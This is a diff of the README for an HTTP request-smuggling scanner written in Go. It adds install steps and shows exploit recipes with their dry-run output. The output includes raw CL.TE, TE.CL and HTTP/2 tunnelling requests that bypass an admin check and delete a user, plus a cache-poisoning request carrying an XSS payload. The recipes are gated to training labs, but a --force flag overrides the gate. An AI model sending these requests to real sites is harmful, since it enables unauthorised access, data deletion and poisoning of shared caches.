@@ -1,14 +1,78 @@
 # smuggler
 
+<p align="center">
+  <img src="https://img.shields.io/badge/Go-1.27%2B-00ADD8?logo=go&logoColor=white" alt="Go version">
+  <img src="https://img.shields.io/badge/License-MIT-green.svg" alt="License">
+  <a href="https://github.com/R0X4R/smuggler/actions/workflows/ci.yml"><img src="https://github.com/R0X4R/smuggler/actions/workflows/ci.yml/badge.svg?branch=main" alt="CI"></a>
+  <a href="https://github.com/R0X4R/smuggler/releases"><img src="https://img.shields.io/github/v/release/R0X4R/smuggler?include_prereleases&label=release" alt="Release"></a>
+  <img src="https://img.shields.io/github/downloads/R0X4R/smuggler/total?label=downloads" alt="Downloads">
+  <a href="https://github.com/R0X4R/smuggler/pkgs/container/smuggler"><img src="https://img.shields.io/badge/ghcr.io-r0x4r%2Fsmuggler-2496ED?logo=docker&logoColor=white" alt="GHCR"></a>
+  <img src="https://img.shields.io/badge/use-authorized%20testing%20only-red" alt="Authorized testing only">
+</p>
+
 A small Go tool that finds HTTP request smuggling bugs. It writes requests byte by byte over `net.Conn` and `tls.Conn`. It skips `net/http` on purpose, because Go's HTTP client cleans up requests and hides the bug.
 
 The bug is simple. A front-end proxy and a back-end app disagree about where a request ends. The extra bytes become the next request.
 
+## Installation
+
+### Go install
+
+```
+go install -v github.com/R0X4R/smuggler@latest
+```
+
+### Build from source
+
+```
+git clone https://github.com/R0X4R/smuggler.git && cd smuggler && go build -o smuggler .
+```
+
+Or put the binary in `$GOPATH/bin`:
+
+```
+git clone https://github.com/R0X4R/smuggler.git && cd smuggler && go install -v
+```
+
+### Pre-built binaries
+
+Every push to `main` builds a `latest` pre-release. Every `v*` tag builds a named release. Grab files from [Releases](https://github.com/R0X4R/smuggler/releases).
+
+| OS | File | Install |
+| --- | --- | --- |
+| Linux and macOS | `smuggler_latest_linux_amd64.tar.gz` | `tar -xzf smuggler_latest_linux_amd64.tar.gz && chmod +x smuggler && sudo mv smuggler /usr/local/bin/` |
+| Windows | `smuggler_latest_windows_amd64.zip` | Extract the zip and add `smuggler.exe` to PATH. |
+
+Swap `latest` for a tag like `v1.0.0` to get that release. Builds cover `linux/amd64`, `linux/arm64`, `darwin/amd64`, `darwin/arm64`, and `windows/amd64`.
+
+### Docker
+
+Images build for `linux/amd64` and `linux/arm64`.
+
+```
+docker pull ghcr.io/r0x4r/smuggler:latest
+# or
+docker pull aumeshan/smuggler:latest
+```
+
+Run it:
+
+```
+docker run --rm -i ghcr.io/r0x4r/smuggler -u https://target.com/ --timeout 5
+docker run --rm -i -v "$(pwd)":/data ghcr.io/r0x4r/smuggler -r /data/request.txt --timeout 5
+docker run --rm -i -v "$(pwd)":/data ghcr.io/r0x4r/smuggler -u https://target.com/ -o /data/results.txt
+```
+
+Build the image yourself:
+
+```
+docker build -t smuggler .
+docker run --rm -i smuggler -h
+```
+
 ## Quick start
 
 ```
-go build -o smuggler .
-
 ./smuggler -u https://target.com/ --timeout 5
 ./smuggler -l targets.txt -j -o results.jsonl
 ./smuggler -r burp-request.txt --timeout 5
@@ -125,12 +189,12 @@ Use this to test the page behind your login. Anonymous pages rarely show smuggli
 
 ## Gated recipes
 
-Recipes do the lab-specific step for you. They are off by default.
+Recipes do the lab step for you. They are off by default.
 
 | Gate | Rule |
 | --- | --- |
 | Target | One target from `-u` or `-r`. No `-l`, no stdin, no positional targets. |
-| Host | Localhost and `*.web-security-academy.net` only. `--force` allows others. |
+| Host | Localhost and `*.web-security-academy.net` only. `--force` allows other hosts. |
 | Send | Dry run by default. Add `--confirm` to send. |
 
 | Recipe | Lab | What it does |
@@ -140,49 +204,302 @@ Recipes do the lab-specific step for you. They are off by default.
 | `admin-clte` | 6 | Smuggles a CL.TE request to `--admin-path` and the delete path. Uses `--internal-host`. |
 | `admin-tecl` | 7 | Same, using TE.CL. |
 
-List recipes:
-
-```
-./smuggler --exploit list
-```
-
-Run one:
-
-```
-./smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth --admin-path /administrator
-./smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth --admin-path /administrator --confirm
-./smuggler -u https://LAB.web-security-academy.net/ --exploit h2-cache --cachebuster 1 --confirm
-./smuggler -r session.txt --exploit admin-tecl --admin-path /manage --delete-user carlos --confirm
-```
-
-### Paths and tunnel flags
+### Exploit flags
 
 No path is hardcoded to `/admin`.
 
-| Flag | Default | Use |
+| Flag | Default | What it does |
 | --- | --- | --- |
-| `--admin-path` | `/admin` | Set the admin panel path. Example: `/administrator` or `/manage`. |
-| `--delete-path` | `<admin-path>/delete?username=<delete-user>` | Set the full delete URL. |
+| `--exploit` | none | Recipe name. Use `list` to print all recipes. |
+| `--confirm` | off | Send the recipe requests. Without it you only get a dry run. |
+| `--force` | off | Allow hosts outside localhost and `*.web-security-academy.net`. |
+| `--admin-path` | `/admin` | Admin panel path. Example: `/administrator` or `/manage`. |
+| `--delete-path` | `<admin-path>/delete?username=<delete-user>` | Full delete URL. Overrides the derived path. |
 | `--delete-user` | `carlos` | User name used in the derived delete URL. |
-| `--internal-host` | `localhost` | Host header for HTTP/1 admin bypass recipes. |
+| `--internal-host` | `localhost` | Host header for the smuggled HTTP/1 admin request. |
 | `--short-path` | `/login` | Short outer HEAD path for reading a tunnelled response. |
 | `--leak-path` | `/` | Page that reflects your input. |
 | `--leak-param` | `search` | Form field that is reflected. |
 | `--leak-length` | `0` | Fixed `Content-Length` for the leak probe. `0` tries a range. |
 | `--cache-path` | `/` | Page to poison in `h2-cache`. |
 | `--cache-target` | `/resources?` | Tunnelled target prefix in `h2-cache`. |
-| `--xss` | `<script>alert(1)</script>` | Payload used by `h2-cache`. |
-| `--pad` | `8000` | `A` padding added to the tunnelled path. |
-| `--cachebuster` | none | Extra query value for safe testing. Drop it for the real poison. |
+| `--xss` | `<script>alert(1)</script>` | Payload in the `h2-cache` tunnelled path. |
+| `--pad` | `8000` | Number of `A` chars added to the tunnelled path. |
+| `--cachebuster` | none | Extra query value for safe testing. Drop it for the final poison. |
 | `-I, --internal-header` | none | Extra internal header for tunnelled requests. Can override a default. |
-| `--confirm` | off | Send the recipe requests. Without it you get a dry run. |
-| `--force` | off | Allow hosts outside localhost and academy labs. |
 
-Example: skip the leak when you already have the key.
+### Recipe commands and output
+
+Each block is collapsed. Click to open.
+
+<details>
+<summary>List recipes</summary>
+
+```bash
+./smuggler --exploit list
+```
+
+```text
+recipes: h2-auth, h2-cache, admin-clte, admin-tecl
+```
+
+</details>
+
+<details>
+<summary>h2-auth: custom admin path</summary>
+
+`--admin-path` sets the admin page. The delete path comes from it. Add `--confirm` to send.
+
+```bash
+./smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth --admin-path /administrator
+```
+
+```text
+[INF] dry run for h2-auth against https://LAB.web-security-academy.net/, add --confirm to send
+--- step 1: leak front-end headers ---
+POST / HTTP/2
+foo: bar\r\nContent-Length: 150\r\n\r\nsearch=x: xyz
+
+search=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA... (657 bytes)
+
+--- step 2: tunnel /administrator ---
+HEAD /login HTTP/2
+foo: bar\r\n\r\nGET /administrator HTTP/1.1\r\nX-SSL-VERIFIED: 1\r\nX-SSL-CLIENT-CN: administrator\r\nX-FRONTEND-KEY: <leaked X-FRONTEND-KEY>\r\n\r\n: xyz
+
+--- step 3: tunnel /administrator/delete?username=carlos ---
+HEAD /login HTTP/2
+foo: bar\r\n\r\nGET /administrator/delete?username=carlos HTTP/1.1\r\nX-SSL-VERIFIED: 1\r\nX-SSL-CLIENT-CN: administrator\r\nX-FRONTEND-KEY: <leaked X-FRONTEND-KEY>\r\n\r\n: xyz
 
 ```
-./smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth -I 'X-FRONTEND-KEY: 1234'
+
+</details>
+
+<details>
+<summary>h2-auth: delete path, leak flags, short path, and known key</summary>
+
+`-I` sets `X-FRONTEND-KEY` and skips the leak at send time. `--delete-path` sets the full delete URL. `--leak-length` sets a fixed length. `--short-path`, `--leak-path`, and `--leak-param` fit the page to your target.
+
+```bash
+./smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth \
+  --admin-path /administrator \
+  --delete-path '/administrator/delete?username=carlos' \
+  --short-path /login \
+  --leak-path / \
+  --leak-param search \
+  --leak-length 180 \
+  -I 'X-FRONTEND-KEY: 1234'
 ```
+
+```text
+[INF] dry run for h2-auth against https://LAB.web-security-academy.net/, add --confirm to send
+--- step 1: leak front-end headers ---
+POST / HTTP/2
+foo: bar\r\nContent-Length: 180\r\n\r\nsearch=x: xyz
+
+search=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA... (687 bytes)
+
+--- step 2: tunnel /administrator ---
+HEAD /login HTTP/2
+foo: bar\r\n\r\nGET /administrator HTTP/1.1\r\nX-SSL-VERIFIED: 1\r\nX-SSL-CLIENT-CN: administrator\r\nX-FRONTEND-KEY: 1234\r\n\r\n: xyz
+
+--- step 3: tunnel /administrator/delete?username=carlos ---
+HEAD /login HTTP/2
+foo: bar\r\n\r\nGET /administrator/delete?username=carlos HTTP/1.1\r\nX-SSL-VERIFIED: 1\r\nX-SSL-CLIENT-CN: administrator\r\nX-FRONTEND-KEY: 1234\r\n\r\n: xyz
+
+```
+
+</details>
+
+<details>
+<summary>h2-cache: cache path, target, payload, padding, and cachebuster</summary>
+
+`--cache-path` is the page to poison. `--cache-target` is the tunnelled path prefix. `--xss` and `--pad` fill the tunnelled path. `--cachebuster` adds a safe test key.
+
+```bash
+./smuggler -u https://LAB.web-security-academy.net/ --exploit h2-cache \
+  --cache-path /home \
+  --cache-target '/static?' \
+  --xss '<script>alert(1)</script>' \
+  --pad 16 \
+  --cachebuster 42
+```
+
+```text
+[INF] dry run for h2-cache against https://LAB.web-security-academy.net/, add --confirm to send
+--- step 1: tunnel a GET through :path ---
+HEAD /home?cachebuster=42 HTTP/1.1\r\nHost: LAB.web-security-academy.net\r\n\r\nGET /static?<script>alert(1)</script>AAAAAAAAAAAAAAAA HTTP/1.1\r\nFoo: bar HTTP/2
+
+--- step 2: check the cache ---
+GET /home?cachebuster=42 HTTP/2
+
+```
+
+With `--confirm` it sends the HEAD poison, then GETs the cache path and prints `SUC` if the payload is in the body. Drop `--cachebuster` for the real poison.
+
+</details>
+
+<details>
+<summary>admin-clte: admin path, internal host, and delete path</summary>
+
+`--admin-path` sets the admin page. `--internal-host` sets the Host header in the smuggled request. `--delete-path` overrides the derived delete URL.
+
+```bash
+./smuggler -u https://LAB.web-security-academy.net/ --exploit admin-clte \
+  --admin-path /manage \
+  --internal-host admin.internal \
+  --delete-path '/internal/remove?user=carlos'
+```
+
+```text
+[INF] dry run for admin-clte against https://LAB.web-security-academy.net/, add --confirm to send
+--- CL.TE admin (/manage) ---
+POST / HTTP/1.1
+Host: LAB.web-security-academy.net
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36
+Content-Length: 64
+Transfer-Encoding: chunked
+Connection: keep-alive
+
+0
+
+GET /manage HTTP/1.1
+Host: admin.internal
+X-Ignore: x
+
+GET / HTTP/1.1
+Host: LAB.web-security-academy.net
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36
+Accept: */*
+Connection: keep-alive
+
+
+--- CL.TE delete (/internal/remove?user=carlos) ---
+POST / HTTP/1.1
+Host: LAB.web-security-academy.net
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:143.0) Gecko/20100101 Firefox/143.0
+Content-Length: 85
+Transfer-Encoding: chunked
+Connection: keep-alive
+
+0
+
+GET /internal/remove?user=carlos HTTP/1.1
+Host: admin.internal
+X-Ignore: x
+
+GET / HTTP/1.1
+Host: LAB.web-security-academy.net
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/135.0.0.0 Safari/537.36 OPR/120.0.0.0
+Accept: */*
+Connection: keep-alive
+
+
+```
+
+</details>
+
+<details>
+<summary>admin-tecl: admin path and delete user</summary>
+
+`--delete-user` fills the derived delete URL when `--delete-path` is not set.
+
+```bash
+./smuggler -u https://LAB.web-security-academy.net/ --exploit admin-tecl \
+  --admin-path /manage \
+  --delete-user bob
+```
+
+```text
+[INF] dry run for admin-tecl against https://LAB.web-security-academy.net/, add --confirm to send
+--- TE.CL admin (/manage) ---
+POST / HTTP/1.1
+Host: LAB.web-security-academy.net
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:143.0) Gecko/20100101 Firefox/143.0
+Content-Length: 4
+Transfer-Encoding: chunked
+Connection: keep-alive
+
+74
+POST /manage HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 15
+
+x=1
+
+0
+
+GET / HTTP/1.1
+Host: LAB.web-security-academy.net
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0
+Accept: */*
+Connection: keep-alive
+
+
+--- TE.CL delete (/manage/delete?username=bob) ---
+POST / HTTP/1.1
+Host: LAB.web-security-academy.net
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36
+Content-Length: 4
+Transfer-Encoding: chunked
+Connection: keep-alive
+
+88
+POST /manage/delete?username=bob HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 15
+
+x=1
+
+0
+
+GET / HTTP/1.1
+Host: LAB.web-security-academy.net
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0
+Accept: */*
+Connection: keep-alive
+
+
+```
+
+</details>
+
+<details>
+<summary>--confirm: real sends on the local lab</summary>
+
+Without `--confirm` the recipe only prints. With it, requests go out. This run uses the local Docker lab on ports `8080` and `8081`.
+
+```bash
+./smuggler -u http://127.0.0.1:8080/ --exploit admin-clte --confirm --admin-path /hello --delete-path /hello --timeout 2
+./smuggler -u http://127.0.0.1:8081/hello --exploit admin-tecl --confirm --admin-path /hello --delete-path /hello --timeout 2
+```
+
+```text
+[INF] CL.TE tunnel for /hello saw statuses [200 200]
+[INF] CL.TE tunnel for /hello saw statuses [200 200]
+[INF] TE.CL tunnel for /hello saw statuses [200 200]
+[INF] TE.CL tunnel for /hello saw statuses [200 200]
+```
+
+</details>
+
+<details>
+<summary>--force: host gate</summary>
+
+Without `--force`, recipes refuse hosts outside localhost and academy labs.
+
+```bash
+./smuggler -u https://example.com/ --exploit admin-clte
+```
+
+```text
+[ERR] refusing admin-clte on example.com: recipes only run on localhost or *.web-security-academy.net unless --force is set
+```
+
+Add `--force` to allow the host. Only do this on hosts you own or have written permission to test.
+
+</details>
 
 ## Lab coverage
 
@@ -238,68 +555,6 @@ docker compose up -d --build
 | `8084` | `VUL` for CL.0 on `/resources`. Quiet on `/hello`. |
 
 The lab is test scaffolding. It is listed in `.git/info/exclude` and is not committed.
-
-## Research notes
-
-The old 2019 tricks still work on soft targets. New work looks at parser differences, not just hangs.
-
-| Item | Why it matters |
-| --- | --- |
-| HTTP/1.1 Must Die, James Kettle, Aug 2025 | Added masked-header checks, 0.CL with early responses, and Expect desync. Made over $200,000 in two weeks and about $350,000 overall. |
-| CVE-2025-32094, Akamai | A broken `Expect` header caused 0.CL and CL.0 across a CDN. 74 customer bounties and a $9,000 award. Expect checks are on the roadmap. |
-| TE.0, Bugcrowd, 2024 | Front-ends that strip `Transfer-Encoding` but leave the chunked body for the back-end. |
-| Chunk extension abuse, w4ke, 2025 | New TE.TE corner. Jetty patched quoted chunk extensions in April 2026. |
-| CVE-2026-26365, Akamai | Bad handling of custom hop-by-hop headers. |
-| CVE-2026-42585, Netty | `Transfer-Encoding` parser bug. |
-| CVE-2026-2833, Pingora | Desync bug in Cloudflare's proxy. |
-| CVE-2026-88773, Citrix NetScaler | Same bug class in an appliance. |
-| CVE-2026-129289, php-fpm | Same bug class in a language runtime. |
-| CRLF-Powered Desync Attacks, Aug 2026 | Uses CRLF injection to cut the whole HTTP stream, not just add one request. |
-
-Disclosed reports:
-
-| Report | Target | Result |
-| --- | --- | --- |
-| #867952 | Helium console | CL.TE. |
-| #919175 | Basecamp | Load balancer to nginx desync. Cache poisoning. $1,700. |
-| #488147 | PayPal sign-in | Cache poisoning. $18,900. |
-| #3589269 | March 2026 | 0.CL. Cites HTTP/1.1 Must Die. |
-| #726773 | labs.data.gov | Smaller report, still paid. |
-| #867577 | unknown | Smaller report, still paid. |
-
-Hunting tip: do not spray every host. Try targets behind a proxy or CDN. Try static files, redirects, and logged-in forms. Try pages where the front-end rewrites headers. `DISCREPANCY` and `CL.0` are cheap. Save timing probes for targets that might really desync.
-
-## Layout
-
-| Path | Job |
-| --- | --- |
-| `main.go` | Entry point, signals, output setup. |
-| `pkg/options.go` | Flag parsing, validation, technique names. |
-| `pkg/rawrequest.go` | Raw request parser and header merge for `-r`. |
-| `pkg/console.go` | Color output, JSON lines, result file. |
-| `pkg/types.go` | Target, header, verdict, and result types. |
-| `core/lib/targets.go` | Load targets from flags, files, and stdin. |
-| `core/lib/probe.go` | Parse targets, dial, frame responses, read status codes. |
-| `core/lib/send.go` | `-send` raw repeater. |
-| `core/lib/replay.go` | `-h2` replay and `-csd` snippet. |
-| `core/lib/detect.go` | Baseline, controls, timing, differential, and TE.TE probes. |
-| `core/lib/http2.go` | Raw HTTP/2 frames, HPACK, hidden h2 fallback. |
-| `core/lib/h2detect.go` | H2.CL, H2.TE, H2.CRLF, and H2.TUNNEL probes. |
-| `core/lib/exploit.go` | Gated recipes and host checks. |
-| `core/lib/runner.go` | Worker pool and summary. |
-| `core/payloads/clte.go` | Cut chunk for CL.TE timing. |
-| `core/payloads/clte_diff.go` | CL.TE request that confirms a stall. |
-| `core/payloads/tecl.go` | Prefix that slips past a CL back-end. |
-| `core/payloads/mutations.go` | TE header matrix, ported from defparam/smuggler. |
-| `core/payloads/cl0.go` | Body that runs as a request. |
-| `core/payloads/pause.go` | Request split across a pause. |
-| `core/payloads/discrepancy.go` | Masked Host headers. |
-| `core/payloads/h2.go` | H2 downgrade and CRLF builders. |
-| `core/payloads/tunnel.go` | H2 tunnelling builders. |
-| `core/payloads/admin.go` | HTTP/1 CL.TE and TE.CL admin payloads. |
-| `core/payloads/control.go` | Clean POST and chunked control. |
-| `core/payloads/get.go` | Plain GET for baselines and follow-ups. |
-| `core/payloads/request.go` | Shared header block for payloads. |
 
 ## Limits
 
